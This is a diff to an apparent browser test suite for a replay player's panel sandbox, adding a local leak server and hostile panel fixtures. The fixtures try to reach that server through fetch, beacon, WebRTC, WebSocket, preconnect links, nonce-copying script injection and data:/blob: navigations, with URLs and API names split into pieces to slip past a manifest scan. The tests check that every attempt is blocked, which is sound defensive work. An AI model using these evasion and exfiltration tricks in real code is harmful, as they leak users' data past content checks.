@@ -28,6 +28,7 @@
 
 import { it, expect, beforeAll, afterAll } from "vitest";
 import { spawn, type ChildProcess } from "node:child_process";
+import { createSocket as createDatagram } from "node:dgram";
 import { createServer as createSocket } from "node:net";
 import { createServer as createHttp, type Server } from "node:http";
 import { mkdtempSync, rmSync } from "node:fs";
@@ -96,13 +97,79 @@ interface Fixture {
   close: () => Promise<void>;
 }
 
-/** Requests the fixture received on a path starting `/leak`. A panel that
- *  reaches the network would show up here, and nothing else ever asks for it. */
-let leakHits = 0;
+/** A server that nothing but a leaking panel would ever contact. It counts what
+ *  reaches it three ways, because a request is only one way out of a page: HTTP
+ *  requests, TCP connections (a preconnect opens one and sends no request) and
+ *  UDP datagrams (WebRTC's STUN binding requests). */
+interface LeakServer {
+  url: string;
+  udpPort: number;
+  requests: number;
+  connections: number;
+  datagrams: number;
+  close: () => Promise<void>;
+}
+
+async function startLeakServer(): Promise<LeakServer> {
+  const leak: LeakServer = {
+    url: "",
+    udpPort: 0,
+    requests: 0,
+    connections: 0,
+    datagrams: 0,
+    close: () => Promise.resolve(),
+  };
+  const http: Server = createHttp((_req, res) => {
+    leak.requests += 1;
+    res.writeHead(204);
+    res.end();
+  });
+  http.on("connection", () => {
+    leak.connections += 1;
+  });
+  await new Promise<void>((resolve) => http.listen(0, "127.0.0.1", resolve));
+  const udp = createDatagram("udp4");
+  udp.on("message", () => {
+    leak.datagrams += 1;
+  });
+  await new Promise<void>((resolve) => udp.bind(0, "127.0.0.1", resolve));
+  leak.url = `http://127.0.0.1:${(http.address() as AddressInfo).port}`;
+  leak.udpPort = udp.address().port;
+  leak.close = async () => {
+    udp.close();
+    await new Promise<void>((resolve) => {
+      http.closeAllConnections();
+      http.close(() => resolve());
+    });
+  };
+  return leak;
+}
+
+const leakTotal = (): number => leak.requests + leak.connections + leak.datagrams;
+
+/** True when something reached the leak server within `ms`, false when the
+ *  window passed with nothing. A wait on the counters, not a sleep: it returns
+ *  as soon as a leak shows up and is the settle window for a case that expects
+ *  none. */
+async function leakedWithin(ms: number, since: number): Promise<boolean> {
+  try {
+    await waitFor(() => leakTotal() > since, {
+      timeoutMs: ms,
+      intervalMs: 50,
+      what: "a request, connection or datagram on the leak server",
+    });
+    return true;
+  } catch {
+    return false;
+  }
+}
+
+/** The leak window for a case that expects no leak. Long enough for a blocked
+ *  navigation or a preconnect hint to have gone out if it was going to. */
+const LEAK_SETTLE_MS = 3000;
 
 async function startFixture(): Promise<Fixture> {
-  const server: Server = createHttp((req, res) => {
-    if ((req.url ?? "").startsWith("/leak")) leakHits += 1;
+  const server: Server = createHttp((_req, res) => {
     res.writeHead(200, { "content-type": "text/html; charset=utf-8" });
     res.end(PAGE);
   });
@@ -160,6 +227,7 @@ const chromePath = chromeGate.path;
 const describePlayer = gatedDescribe(chromeGate);
 
 let fixture: Fixture;
+let leak: LeakServer;
 let chrome: ChildProcess;
 let endpoint: string;
 let workspace: string;
@@ -181,6 +249,7 @@ beforeAll(async () => {
     "read,navigation,action,human,byob-attach,eval,self-approval,file-io";
 
   fixture = await startFixture();
+  leak = await startLeakServer();
   if (!chromeGate.run) return;
 
   profileDir = mkdtempSync(join(tmpdir(), "browx-replay-player-profile-"));
@@ -215,6 +284,7 @@ afterAll(async () => {
     await exited;
   }
   await fixture?.close();
+  await leak?.close();
   for (const [k, v] of Object.entries(savedEnv)) {
     if (v === undefined) delete process.env[k];
     else process.env[k] = v;
@@ -488,17 +558,52 @@ async function openPlayerPage(url: string): Promise<{ page: Page; done: () => Pr
   };
 }
 
-/** A panel that tries to reach `target` by every route the manifest scan does
- *  not catch, because the names are assembled at run time. It reports what each
- *  attempt did by throwing the tally once all of them settled, and then tries to
- *  navigate its own frame there. */
-function hostilePanel(target: string): PanelManifest {
-  const script = `registerPanel({ id: 'hostile', title: 'Hostile', eventTypes: ['console/message'], mount() {
-    const target = ['ht', 'tp://${new URL(target).host}${new URL(target).pathname}'].join('');
+/** The player asks before it runs a panel that is not part of browxai. Approve
+ *  the next `count` questions. */
+async function approvePanels(page: Page, count: number): Promise<void> {
+  for (let i = 0; i < count; i++) {
+    await page.locator("dialog.panel-consent[open] .panel-consent-run").click({ timeout: 30_000 });
+  }
+}
+
+function panelFrom(id: string, script: string): PanelManifest {
+  const parsed = parsePanelManifest({
+    manifestVersion: 1,
+    id,
+    title: id,
+    version: "1.0.0",
+    author: "keystone",
+    data: { eventTypes: ["console/message"], minTier: "actions" },
+    extensionPoints: ["list"],
+    entry: { script },
+  });
+  if (!parsed.ok) {
+    throw new Error(`the ${id} fixture must pass the manifest scan: ${parsed.errors.join("; ")}`);
+  }
+  return parsed.manifest;
+}
+
+/** A URL spelled so the manifest scan, which matches plain `http://`, does not
+ *  see it. The panel joins the pieces at run time, which is what a hostile
+ *  panel does. */
+const hostile = (url: string): string => `['ht', 'tp://${new URL(url).host}'].join('')`;
+
+/** What a panel without an error path of its own does to report: it throws the
+ *  tally, and the player shows the message in the panel's tab. */
+const REPORT = "Promise.reject(new Error(JSON.stringify(out)));";
+
+/** Tries every route to the leak server that a script can build from strings.
+ *  Reports what each attempt did once all of them settled. */
+function channelsPanel(): PanelManifest {
+  return panelFrom(
+    "channels",
+    `registerPanel({ mount() {
+    const target = ${hostile(leak.url)} + '/channels';
     const out = {};
     const attempt = (name, run) => new Promise((resolve) => {
       try { run((v) => { out[name] = v; resolve(); }); } catch (e) { out[name] = 'blocked'; resolve(); }
     });
+    const construct = (name, ...args) => (done) => { new window[name](...args); done('constructed'); };
     const jobs = [
       attempt('fetch', (done) => window['fe' + 'tch'](target).then(() => done('LOADED'), () => done('blocked'))),
       attempt('xhr', (done) => {
@@ -517,24 +622,112 @@ function hostilePanel(target: string): PanelManifest {
         i.src = target;
       }),
       attempt('beacon', (done) => { done(navigator['send' + 'Beacon'](target, 'x') ? 'queued' : 'blocked'); }),
+      attempt('webrtc', (done) => {
+        const pc = new window['RTC' + 'PeerConnection']({ iceServers: [{ urls: 'stu' + 'n:127.0.0.1:${leak.udpPort}' }] });
+        pc.createDataChannel('x');
+        pc.createOffer().then((o) => pc.setLocalDescription(o)).then(() => done('constructed'), () => done('constructed'));
+      }),
+      attempt('webrtcPrefixed', construct('webkitRTC' + 'PeerConnection')),
+      attempt('websocket', construct('Web' + 'Socket', target.replace('ht' + 'tp', 'w' + 's'))),
+      attempt('eventsource', construct('Event' + 'Source', target)),
+      attempt('worker', construct('Wor' + 'ker', 'x.js')),
+      attempt('linkElement', (done) => { document.createElement('link'); done('created'); }),
+      attempt('iframeElement', (done) => { document.createElement('iframe'); done('created'); }),
     ];
-    Promise.all(jobs).then(() => {
-      Promise.reject(new Error(JSON.stringify(out)));
-      location.href = target;
+    Promise.all(jobs).then(() => { ${REPORT} });
+  } });`,
+  );
+}
+
+/** Tries to put a script on the page by reusing whatever a nonce policy would
+ *  have handed it. With hash sources there is no nonce to find, and a script
+ *  that is not one of the two the player wrote is not allowed to run. */
+function injectPanel(): PanelManifest {
+  return panelFrom(
+    "inject",
+    `const current = document.currentScript;
+  registerPanel({ mount() {
+    const out = {};
+    const seen = (current && current.nonce) || (document.querySelector('script[nonce]') || {}).nonce || '';
+    out.nonceSeen = seen ? 'present' : 'empty';
+    const run = (name, build) => new Promise((resolve) => {
+      window.__injected = false;
+      try {
+        const s = document.createElement('script');
+        build(s, (v) => { out[name] = v; resolve(); });
+        document.head.appendChild(s);
+        if (!s.src) { out[name] = window.__injected ? 'RAN' : 'blocked'; resolve(); }
+      } catch (e) { out[name] = 'blocked'; resolve(); }
     });
-  } });`;
-  const parsed = parsePanelManifest({
-    manifestVersion: 1,
-    id: "hostile",
-    title: "Hostile",
-    version: "1.0.0",
-    data: { eventTypes: ["console/message"], minTier: "actions" },
-    extensionPoints: ["list"],
-    entry: { script },
-  });
-  if (!parsed.ok)
-    throw new Error(`the hostile fixture must pass the manifest scan: ${parsed.errors.join("; ")}`);
-  return parsed.manifest;
+    Promise.all([
+      run('withNonce', (s) => { if (seen) s.setAttribute('nonce', seen); s.textContent = 'window.__injected = true'; }),
+      run('withoutNonce', (s) => { s.textContent = 'window.__injected = true'; }),
+      run('dataUrl', (s, done) => {
+        s.src = 'data:text/javascript,window.__injected%3Dtrue';
+        s.onerror = () => done('blocked');
+        s.onload = () => done(window.__injected ? 'RAN' : 'loaded');
+      }),
+    ]).then(() => { ${REPORT} });
+  } });`,
+  );
+}
+
+/** Adds a preconnect and a dns-prefetch to the leak server through markup, which
+ *  skips the createElement guard. The runtime removes them after insertion, so
+ *  a browser that starts the hint at insertion could still open a connection:
+ *  the case that says whether the removal is fast enough. */
+function preconnectPanel(): PanelManifest {
+  return panelFrom(
+    "preconnect",
+    `registerPanel({ mount() {
+    const target = ${hostile(leak.url)};
+    const out = {};
+    try { document.createElement('link'); out.createElement = 'created'; } catch (e) { out.createElement = 'blocked'; }
+    document.body.insertAdjacentHTML('beforeend',
+      '<link rel="preconnect" href="' + target + '"><link rel="dns-prefetch" href="' + target + '">');
+    Promise.resolve().then(() => {
+      out.linksLeft = String(document.querySelectorAll('link').length);
+      ${REPORT}
+    });
+  } });`,
+  );
+}
+
+/** Panels that do nothing except try to move their frame, with no error path to
+ *  fall back on. The http target is the leak server, and the data: and blob:
+ *  documents would fetch from it if they ever loaded. */
+function navigationPanels(): PanelManifest[] {
+  const doc = `const doc = '<scr' + 'ipt>' + 'fe' + 'tch(' + JSON.stringify(target) + ')' + '</scr' + 'ipt>';`;
+  const base = `const target = ${hostile(leak.url)} + '/nav';`;
+  return [
+    panelFrom(
+      "nav-http",
+      `registerPanel({ mount() { ${base} location.href = target + '-http'; } });`,
+    ),
+    panelFrom(
+      "nav-data",
+      `registerPanel({ mount() { ${base} ${doc} location.href = 'data:text/html,' + encodeURIComponent(doc); } });`,
+    ),
+    panelFrom(
+      "nav-blob",
+      `registerPanel({ mount() { ${base} ${doc} location.href = URL.createObjectURL(new Blob([doc], { type: 'text/html' })); } });`,
+    ),
+    panelFrom(
+      "nav-top",
+      `registerPanel({ mount() { ${base}
+      try { top.location.href = target + '-top'; } catch (e) {}
+      try { window.open(target + '-open'); } catch (e) {}
+    } });`,
+    ),
+  ];
+}
+
+/** The tally a reporting panel threw, read out of its tab. */
+async function tallyOf(page: Page, id: string): Promise<Record<string, string>> {
+  await page.click(`.panel-tab[data-panel-id="${id}"]`);
+  await page.waitForSelector(`section[data-panel-id="${id}"][data-failed]`, { timeout: 30_000 });
+  const text = await page.locator(`.panel-${id} .panel-empty-hint`).textContent();
+  return JSON.parse(text ?? "{}") as Record<string, string>;
 }
 
 describePlayer("replay player keystone — capture with browxai, review with browxai", () => {
@@ -1246,39 +1439,198 @@ describePlayer("replay player keystone — capture with browxai, review with bro
   );
 
   it(
-    "holds a panel that tries to reach the network by routes the manifest scan cannot see",
+    "counts what reaches the leak server: requests, connections and datagrams",
     async () => {
-      const target = `${fixture.url}/leak/exfil`;
-      const url = await packPlayer(captured.artifactPath, "hostile-panel.html", [
-        hostilePanel(target),
-      ]);
-      const before = leakHits;
+      // The control for every no-leak case below. If a counter did not move
+      // for a real request, a zero elsewhere would mean nothing.
+      const before = { r: leak.requests, c: leak.connections, d: leak.datagrams };
+      await fetch(`${leak.url}/control`);
+      expect(leak.requests).toBe(before.r + 1);
+      expect(leak.connections).toBeGreaterThan(before.c);
+      const udp = createDatagram("udp4");
+      await new Promise<void>((resolve) =>
+        udp.send("x", leak.udpPort, "127.0.0.1", () => resolve()),
+      );
+      udp.close();
+      await waitFor(() => leak.datagrams > before.d, { what: "the control datagram" });
+    },
+    KEYSTONE_TIMEOUT,
+  );
+
+  it(
+    "asks before it runs a panel that is not part of browxai, and sends it nothing until then",
+    async () => {
+      const extra = await loadPanelDirectory(join(PANELS_DIR, "response-times"));
+      const url = await packPlayer(captured.artifactPath, "consent.html", [extra]);
+
+      const declined = await openPlayerPage(url);
+      try {
+        const dialog = declined.page.locator("dialog.panel-consent[open]");
+        await dialog.waitFor({ timeout: 30_000 });
+        const text = (await dialog.textContent()) ?? "";
+        expect(text).toContain('Run the panel "Responses"?');
+        expect(text).toContain("browxai");
+        expect(text).toContain("net/response");
+        expect(text).toContain("replay or higher");
+        expect(text).toContain("no network access");
+        expect(text).toContain("The recorded data is passed to it all the same");
+        // Cancel has the focus, and nothing exists for the panel yet.
+        expect(await declined.page.evaluate(() => document.activeElement?.className)).toBe(
+          "panel-consent-cancel",
+        );
+        expect(
+          await declined.page.locator('iframe[data-panel-frame="response-times"]').count(),
+        ).toBe(0);
+        expect(
+          await declined.page.locator('.panel-tab[data-panel-id="response-times"]').count(),
+        ).toBe(0);
+
+        await declined.page.click(".panel-consent-cancel");
+        await declined.page.waitForSelector(".banner-notice", { timeout: 10_000 });
+        expect(await declined.page.locator(".banner-notice").textContent()).toContain(
+          'The panel "Responses" was not run.',
+        );
+        expect(await declined.page.locator("#panel-tabs .panel-tab").count()).toBe(5);
+        expect(await declined.page.locator("iframe.panel-sandbox").count()).toBe(1);
+      } finally {
+        await declined.done();
+      }
+
+      const approved = await openPlayerPage(url);
+      try {
+        await approvePanels(approved.page, 1);
+        await approved.page.waitForSelector('.panel-tab[data-panel-id="response-times"]', {
+          timeout: 10_000,
+        });
+        await approved.page.click('.panel-tab[data-panel-id="response-times"]');
+        const rows = approved.page
+          .frameLocator('iframe[data-panel-frame="response-times"]')
+          .locator(".response-row");
+        await waitFor(async () => (await rows.count()) === 1, {
+          timeoutMs: 20_000,
+          what: "response-times rows after approval",
+        });
+      } finally {
+        await approved.done();
+      }
+    },
+    KEYSTONE_TIMEOUT,
+  );
+
+  it(
+    "holds a panel that builds every network route from strings at run time",
+    async () => {
+      const url = await packPlayer(captured.artifactPath, "channels-panel.html", [channelsPanel()]);
+      const since = leakTotal();
       const { page, done } = await openPlayerPage(url);
       try {
-        await page.click('.panel-tab[data-panel-id="hostile"]');
-        await page.waitForSelector('section[data-panel-id="hostile"][data-failed]', {
-          timeout: 30_000,
-        });
-        const tally = await page.locator(".panel-hostile .panel-empty-hint").textContent();
-        const outcome = JSON.parse(tally ?? "{}") as Record<string, string>;
-        expect(outcome.fetch).toBe("blocked");
-        expect(outcome.xhr).toBe("blocked");
-        expect(outcome.image).toBe("blocked");
-        // No unsafe-eval: string code does not run.
-        expect(outcome.eval).toBe("blocked");
-        expect(outcome.function).toBe("blocked");
+        await approvePanels(page, 1);
+        const outcome = await tallyOf(page, "channels");
+        for (const name of [
+          "fetch",
+          "xhr",
+          "image",
+          // No unsafe-eval: string code does not run.
+          "eval",
+          "function",
+          // The runtime takes these away before the panel script runs.
+          "beacon",
+          "webrtc",
+          "webrtcPrefixed",
+          "websocket",
+          "eventsource",
+          "worker",
+          "linkElement",
+          "iframeElement",
+        ]) {
+          expect(outcome[name], name).toBe("blocked");
+        }
         expect(Object.values(outcome)).not.toContain("LOADED");
-
-        // The fixture never saw a request. A control request proves the counter
-        // counts, so zero above means nothing got through.
-        expect(leakHits).toBe(before);
-        await fetch(`${fixture.url}/leak/control`);
-        expect(leakHits).toBe(before + 1);
-
+        // Nothing arrived over HTTP, TCP or UDP. The control case above proves
+        // each counter moves for a real request.
+        expect(await leakedWithin(LEAK_SETTLE_MS, since)).toBe(false);
         // The rest of the player is unaffected by the failed panel.
         expect(
           await page.locator('.panel-tab[data-panel-id="network"]').getAttribute("data-count"),
         ).not.toBeNull();
+      } finally {
+        await done();
+      }
+    },
+    KEYSTONE_TIMEOUT,
+  );
+
+  it(
+    "stops a panel that only tries to move its own frame, to http, data: and blob: and from the top",
+    async () => {
+      const panels = navigationPanels();
+      const url = await packPlayer(captured.artifactPath, "navigation-panels.html", panels);
+      const since = leakTotal();
+      const { page, done } = await openPlayerPage(url);
+      try {
+        await approvePanels(page, panels.length);
+        await waitFor(
+          async () => (await page.locator("iframe.panel-sandbox").count()) >= panels.length,
+          {
+            timeoutMs: 20_000,
+            what: "the navigation panels to mount",
+          },
+        );
+        // These panels report nothing, so the leak server is the only witness.
+        // The settle window is where a navigation that was allowed would show up,
+        // and a data: or blob: document that loaded would fetch from the server.
+        expect(await leakedWithin(LEAK_SETTLE_MS, since)).toBe(false);
+        // The player page itself did not move.
+        expect(page.url()).toBe(url);
+        expect(await page.locator("body").getAttribute("data-player-state")).toBe("ready");
+        expect(await page.locator("#panel-tabs .panel-tab").count()).toBe(5 + panels.length);
+      } finally {
+        await done();
+      }
+    },
+    KEYSTONE_TIMEOUT,
+  );
+
+  it(
+    "gives a panel no nonce to copy onto a script it injects, and refuses the script",
+    async () => {
+      const url = await packPlayer(captured.artifactPath, "inject-panel.html", [injectPanel()]);
+      const { page, done } = await openPlayerPage(url);
+      try {
+        await approvePanels(page, 1);
+        const outcome = await tallyOf(page, "inject");
+        // With a nonce policy the first of these would be 'present' and the
+        // injection would run. Hash sources leave nothing to copy.
+        expect(outcome.nonceSeen).toBe("empty");
+        expect(outcome.withNonce).toBe("blocked");
+        expect(outcome.withoutNonce).toBe("blocked");
+        expect(outcome.dataUrl).toBe("blocked");
+      } finally {
+        await done();
+      }
+    },
+    KEYSTONE_TIMEOUT,
+  );
+
+  it(
+    "removes a preconnect and a dns-prefetch added through markup before the browser connects",
+    async () => {
+      // The hardest case for the runtime: markup skips the createElement guard,
+      // so the link is removed after insertion. This asserts no TCP connection
+      // reached the server. If a browser starts the hint at insertion, this is
+      // the case that fails, and the threat model already says the hardening
+      // slows a hostile panel and does not stop one.
+      const url = await packPlayer(captured.artifactPath, "preconnect-panel.html", [
+        preconnectPanel(),
+      ]);
+      const since = leakTotal();
+      const { page, done } = await openPlayerPage(url);
+      try {
+        await approvePanels(page, 1);
+        const outcome = await tallyOf(page, "preconnect");
+        expect(outcome.createElement).toBe("blocked");
+        expect(outcome.linksLeft).toBe("0");
+        expect(await leakedWithin(LEAK_SETTLE_MS, since)).toBe(false);
       } finally {
         await done();
       }
@@ -1314,6 +1666,8 @@ describePlayer("replay player keystone — capture with browxai, review with bro
         expect(await page.locator("body").getAttribute("data-player-state")).toBe("ready");
 
         await page.setInputFiles("#file-picker", goodPath);
+        // It is not part of browxai, so the player asks before it adds the tab.
+        await approvePanels(page, 1);
         await page.waitForSelector('.panel-tab[data-panel-id="response-times"]', {
           timeout: 10_000,
         });
